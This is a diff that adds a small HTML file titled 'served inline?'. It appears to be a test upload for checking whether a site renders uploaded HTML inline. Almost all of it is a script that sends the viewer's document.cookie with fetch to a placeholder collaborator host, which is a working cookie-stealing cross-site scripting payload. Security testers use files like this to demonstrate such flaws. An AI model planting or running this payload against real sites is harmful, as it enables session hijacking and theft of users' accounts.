@@ -1,0 +1,4 @@
+<!DOCTYPE html><html><body>
+<h1>served inline?</h1>
+<script>fetch('https://REPLACE-WITH-YOUR-COLLABORATOR.com/c?c='+document.cookie).then(()=>{})</script>
+</body></html>
